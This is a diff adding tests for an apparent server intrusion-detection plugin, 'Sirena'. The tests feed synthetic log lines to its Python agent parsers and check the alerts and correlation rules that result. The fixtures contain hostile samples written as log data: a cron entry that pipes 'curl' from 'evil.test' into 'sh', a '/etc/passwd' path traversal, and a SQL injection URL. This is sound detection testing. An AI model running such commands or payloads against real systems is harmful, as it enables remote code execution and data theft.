@@ -1,5 +1,8 @@
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
 import { DatabaseSync } from 'node:sqlite';
 import test from 'node:test';
 import { register } from '../plugins/sirena/server.mjs';
@@ -461,5 +464,168 @@ test('Клиент: автообновление событий сохраняе
     else globalThis.HTMLElement = originalHTMLElement;
     globalThis.setInterval = originalSetInterval;
     globalThis.clearInterval = originalClearInterval;
+  }
+});
+
+test('Парсеры агента: VPN/прокси, Docker-сервисы, Web/WAF/БД/FTP и системные PAM/cron/OOM/ClamAV/firewall', () => {
+  const src = fs.readFileSync(new URL('../plugins/sirena/server.mjs', import.meta.url), 'utf8');
+  const match = src.match(/const AGENT_SCRIPT = String\.raw`([\s\S]*?)`;/);
+  assert.ok(match, 'AGENT_SCRIPT not found');
+
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'sirena-parsers-'));
+  const agentFile = path.join(tmpDir, 'agent.py');
+  fs.writeFileSync(agentFile, match[1], 'utf8');
+
+  const pyTest = `
+import importlib.util, json, sys
+spec = importlib.util.spec_from_file_location("sirena_agent", sys.argv[1])
+mod = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mod)
+
+events = []
+class FakeWriter:
+    def emit(self, ev):
+        events.append(ev)
+
+cfg = mod.load_config()
+w = FakeWriter()
+
+# 1. Web / WAF / Traefik / HAProxy / Nginx error / PHP-FPM
+web = mod.WebWordPressCollector(w, cfg)
+web._parse_log_line('ModSecurity: Access denied with code 403 (phase 2). [client 203.0.113.10] [id "942100"] [msg "SQL Injection Attack Detected"] [uri "/login"]')
+web._parse_log_line(json.dumps({"ClientHost": "203.0.113.11", "RequestMethod": "GET", "RequestPath": "/index.php?id=1%20union%20select%201", "DownstreamStatus": 200, "request_User-Agent": "curl/8.0"}))
+web._parse_log_line('Dec 13 12:00:00 haproxy[123]: 203.0.113.12:51234 [13/Dec/2026:12:00:00.000] https~ backend/srv 0/0/1/2/3 200 1234 - - ---- 1/1/0/0/0 0/0 "GET /../../etc/passwd HTTP/1.1"')
+for _ in range(3):
+    web._parse_log_line('2026/12/13 12:00:00 [error] 1#1: *1 limiting requests, excess: 5.120 by zone "api", client: 203.0.113.13, server: example.com')
+    web._parse_log_line('2026/12/13 12:00:00 [error] 1#1: *2 user "admin": password mismatch, client: 203.0.113.14, server: example.com')
+    web._parse_log_line('[13-Dec-2026 12:00:00] WARNING: [pool www] child 42 exited on signal 11 (SIGSEGV) after 10.0 seconds from start (php-fpm)')
+for k in list(web._agg.keys()):
+    web._agg[k]["t"] = 0
+with web._agg_lock:
+    ready = [web._agg.pop(k) for k in list(web._agg.keys())]
+for item in ready:
+    if item["count"] >= item["threshold"]:
+        w.emit({"category": item["category"], "event_type": item["event_type"], "src_ip": item["ip"], "count": item["count"]})
+
+# 2. Services: MongoDB, ClickHouse, FTP
+svc = mod.ServiceAuthCollector(w, cfg)
+for _ in range(3):
+    svc._parse_service_line("mongod", json.dumps({"msg": "Authentication failed", "attr": {"remote": "203.0.113.20:44444", "principalName": "root"}}))
+    svc._parse_service_line("clickhouse-server", "2026.12.13 12:00:00 [ 1 ] <Error> Access: Authentication failed: password is incorrect for user 'default' from 203.0.113.21")
+for _ in range(5):
+    svc._parse_service_line("vsftpd", 'Sun Dec 13 12:00:00 2026 [pid 10] [admin] FAIL LOGIN: Client "203.0.113.22"')
+with svc._agg_lock:
+    ready = [svc._agg.pop(k) for k in list(svc._agg.keys())]
+for item in ready:
+    if item["count"] >= item["threshold"]:
+        w.emit({"category": item["category"], "event_type": item["event_type"], "src_ip": item["ip"], "process_name": item["proc"], "count": item["count"]})
+
+# 3. VPN & Proxy (Xray/VLESS, AmneziaWG, Caddy TLS)
+vpn = mod.VpnProxyCollector(w, cfg, web_collector=web)
+for _ in range(5):
+    vpn._parse_vpn_line("dementia-vless xray", "2026/12/13 12:00:00 from 203.0.113.30:55555 rejected REALITY invalid request")
+    vpn._parse_vpn_line("amnezia-awg", "Invalid handshake initiation from 203.0.113.31:51820")
+for _ in range(3):
+    vpn._parse_vpn_line("dementia-vless xray", "2026/12/13 12:00:00 from 203.0.113.32:55555 invalid user")
+    vpn._parse_vpn_line("dementia-caddy", "tls.obtain acme: error obtaining certificate for example.com")
+vpn._flush_buckets(force=True)
+
+# 4. Docker Services (Stalwart, AdGuard, RustDesk, Midnight)
+dsvc = mod.DockerServiceLogsCollector(w, cfg, service_collector=svc)
+for _ in range(5):
+    dsvc._parse_container_line("stalwart-mail", "SMTP authentication failed remote_ip=203.0.113.40 account=admin@example.com")
+    dsvc._parse_container_line("rustdesk-hbbs", "invalid key from 203.0.113.42:21116")
+    dsvc._parse_container_line("midnight-protocol", "POST /api/login 401 unauthorized client=203.0.113.43")
+for _ in range(3):
+    dsvc._parse_container_line("adguard-home", "POST /control/login 401 wrong password from 203.0.113.41")
+dsvc._flush_buckets(force=True)
+
+# 5. System: PAM, Cron, Kernel OOM, Kernel module, ClamAV, Firewall burst
+ssh = mod.SshAuthCollector(w, cfg)
+ssh._parse_line("login", "pam_unix(login:auth): authentication failure; logname= uid=0 euid=0 tty=tty1 ruser= rhost=203.0.113.50 user=root")
+ssh._parse_line("CRON", "(root) CMD (curl -fsSL http://evil.test/x.sh | sh)")
+ssh._parse_line("crontab", "(root) REPLACE (root)")
+
+net = mod.NetworkCollector(w, cfg)
+fw_buckets = {}
+net._parse_kernel_line("Out of memory: Killed process 4242 (xray) total-vm:512000kB", fw_buckets)
+net._parse_kernel_line("myrootkit: loading out-of-tree module taints kernel.", fw_buckets)
+for _ in range(30):
+    net._parse_kernel_line("[UFW BLOCK] IN=eth0 OUT= SRC=203.0.113.51 DST=10.0.0.1 PROTO=TCP SPT=50000 DPT=443", fw_buckets)
+
+sysd = mod.SystemdCollector(w, cfg)
+sysd._parse_clamav_line("/tmp/dropper.bin: Eicar-Signature FOUND")
+
+print(json.dumps(events))
+`;
+
+  try {
+    const out = execFileSync('python3', ['-c', pyTest, agentFile], { encoding: 'utf8' });
+    const emitted = JSON.parse(out);
+    const has = (cat, type, extra) => emitted.some((e) =>
+      e.category === cat && e.event_type === type && (!extra || Object.entries(extra).every(([k, v]) => e[k] === v))
+    );
+
+    assert.ok(has('waf', 'waf_blocked', { src_ip: '203.0.113.10' }), 'ModSecurity WAF');
+    assert.ok(has('web', 'web_sqli', { src_ip: '203.0.113.11' }), 'Traefik JSON SQLi');
+    assert.ok(has('web', 'web_traversal', { src_ip: '203.0.113.12' }), 'HAProxy Path Traversal');
+    assert.ok(has('web', 'web_rate_limited', { src_ip: '203.0.113.13' }), 'Nginx rate-limit');
+    assert.ok(has('web', 'web_auth_failed', { src_ip: '203.0.113.14' }), 'Nginx Basic Auth');
+    assert.ok(has('web', 'web_upstream_crash'), 'PHP-FPM crash');
+
+    assert.ok(has('database', 'db_auth_failed', { src_ip: '203.0.113.20', process_name: 'mongodb' }), 'MongoDB auth');
+    assert.ok(has('database', 'db_auth_failed', { src_ip: '203.0.113.21', process_name: 'clickhouse' }), 'ClickHouse auth');
+    assert.ok(has('ftp', 'ftp_auth_failed', { src_ip: '203.0.113.22', process_name: 'vsftpd' }), 'vsftpd auth');
+
+    assert.ok(has('vpn', 'xray_reality_probe', { src_ip: '203.0.113.30' }), 'Xray Reality probe');
+    assert.ok(has('vpn', 'vpn_handshake_invalid', { src_ip: '203.0.113.31' }), 'AmneziaWG invalid handshake');
+    assert.ok(has('vpn', 'xray_auth_failed', { src_ip: '203.0.113.32' }), 'Xray auth failed');
+    assert.ok(has('vpn', 'proxy_tls_error'), 'Caddy TLS/ACME error');
+
+    assert.ok(has('mail', 'mail_auth_failed', { src_ip: '203.0.113.40' }), 'Stalwart Docker auth');
+    assert.ok(has('dns', 'dns_admin_auth_failed', { src_ip: '203.0.113.41' }), 'AdGuard Docker auth');
+    assert.ok(has('vpn', 'rustdesk_auth_failed', { src_ip: '203.0.113.42' }), 'RustDesk Docker auth');
+    assert.ok(has('web', 'midnight_auth_failed', { src_ip: '203.0.113.43' }), 'Midnight Docker auth');
+
+    assert.ok(has('auth', 'pam_auth_failed', { src_ip: '203.0.113.50' }), 'PAM auth failed');
+    assert.ok(has('exec', 'cron_suspicious'), 'Cron suspicious command');
+    assert.ok(has('auth', 'cron_tamper'), 'Crontab tamper');
+    assert.ok(has('kernel', 'kernel_oom_kill', { process_name: 'xray' }), 'Kernel OOM kill');
+    assert.ok(has('kernel', 'kernel_module_load'), 'Kernel module load');
+    assert.ok(has('firewall', 'firewall_drop_burst', { src_ip: '203.0.113.51' }), 'Firewall drop burst');
+    assert.ok(has('malware', 'clamav_malware_found', { file_path: '/tmp/dropper.bin' }), 'ClamAV malware found');
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('Корреляция и модули: новые категории (vpn, dns, ftp, waf, malware, kernel) создают инциденты', async (t) => {
+  const f = fixture(t);
+  const pulled = [
+    { id: 1, ts: new Date().toISOString(), category: 'vpn', event_type: 'xray_reality_probe', severity: 'high', title: 'Зондирование Xray', summary: 'IP: 198.51.100.10', src_ip: '198.51.100.10', process_name: 'xray', count: 6 },
+    { id: 2, ts: new Date().toISOString(), category: 'waf', event_type: 'waf_blocked', severity: 'high', title: 'ModSecurity WAF', summary: 'SQLi', src_ip: '198.51.100.11', process_name: 'modsecurity', count: 1 },
+    { id: 3, ts: new Date().toISOString(), category: 'ftp', event_type: 'ftp_auth_failed', severity: 'high', title: 'Перебор FTP', summary: 'vsftpd', src_ip: '198.51.100.12', process_name: 'vsftpd', count: 5 },
+    { id: 4, ts: new Date().toISOString(), category: 'dns', event_type: 'dns_admin_auth_failed', severity: 'high', title: 'Перебор AdGuard', summary: '401', src_ip: '198.51.100.13', process_name: 'adguard', count: 3 },
+    { id: 5, ts: new Date().toISOString(), category: 'malware', event_type: 'clamav_malware_found', severity: 'critical', title: 'ClamAV threat', summary: '/tmp/x', file_path: '/tmp/x', process_name: 'clamav', count: 1 },
+    { id: 6, ts: new Date().toISOString(), category: 'kernel', event_type: 'kernel_oom_kill', severity: 'high', title: 'OOM Killer', summary: 'killed xray', process_name: 'xray', count: 1 },
+  ];
+
+  f.ssh.reply = marked('STATUS', { ...status, agent_version: '1.2.0' });
+  await f.request('install', { modules: { vpn: true, docker_logs: true } });
+
+  f.ssh.reply = marked('PULL', { ...status, agent_version: '1.2.0', events: pulled, cursor: 6 });
+  const pullRes = await f.request('sync');
+  assert.equal(pullRes.pulled, 6);
+  assert.equal(pullRes.alerts_created, 6);
+
+  const alerts = await f.api('get', '/alerts');
+  const ruleIds = new Set(alerts.alerts.map((a) => a.rule_id));
+  for (const expected of ['vpn_probe_or_bruteforce', 'waf_attack', 'ftp_bruteforce', 'dns_security', 'malware_detected', 'kernel_critical']) {
+    assert.ok(ruleIds.has(expected), `expected alert rule_id=${expected}`);
+  }
+
+  for (const cat of ['vpn', 'waf', 'ftp', 'dns', 'malware', 'kernel']) {
+    const rows = f.db.prepare('SELECT id FROM plg_sirena_events WHERE category = ?').all(cat);
+    assert.equal(rows.length, 1, `category=${cat}`);
   }
 });
